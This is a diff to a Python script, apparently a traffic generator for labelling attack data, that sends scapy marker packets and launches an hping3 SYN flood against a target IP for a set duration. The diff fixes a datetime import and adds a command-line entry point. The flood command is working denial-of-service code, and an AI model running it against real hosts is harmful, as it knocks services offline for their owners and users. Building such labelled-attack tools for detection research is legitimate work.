@@ -1,5 +1,5 @@
 from scapy.all import send, IP, TCP
-from datetime import datetime
+import datetime
 from os import system
 from time import sleep
 
@@ -11,11 +11,11 @@ def send_marker(marker_type, victim_ip):
     )
     send(marker_packet, verbose=0)
 
-def simulate_attack(victim_ip, type_attack="syn_flood", duration=60):
+def attack_simulator(victim_ip, type_attack="syn_flood", duration=60):
     # Send start marker of the attack
     send_marker("start", victim_ip)
-    start_time = datetime.now(datetime.timezone.utc).isoformat()
-    
+    start_time = datetime.datetime.now(datetime.timezone.utc).isoformat()
+
     # Run the attack
     if type_attack == "syn_flood":
         system(f"hping3 -S -p 80 --flood {victim_ip} &")
@@ -29,6 +29,20 @@ def simulate_attack(victim_ip, type_attack="syn_flood", duration=60):
     if type_attack == "syn_flood":
         system("pkill hping3")
     send_marker("end", victim_ip)
-    end_time = datetime.now(datetime.timezone.utc).isoformat()
+    end_time = datetime.datetime.now(datetime.timezone.utc).isoformat()
     
     return start_time, end_time
+
+if __name__ == "__main__":
+    import argparse
+
+    parser = argparse.ArgumentParser(description="Simulate a network attack.")
+    parser.add_argument("victim_ip", help="IP address of the victim")
+    parser.add_argument("--type", default="syn_flood", help="Type of attack (default: syn_flood)")
+    parser.add_argument("--duration", type=int, default=60, help="Duration of the attack in seconds (default: 60)")
+
+    args = parser.parse_args()
+
+    start, end = attack_simulator(args.victim_ip, args.type, args.duration)
+    print(f"Attack started at: {start}")
+    print(f"Attack ended at: {end}")
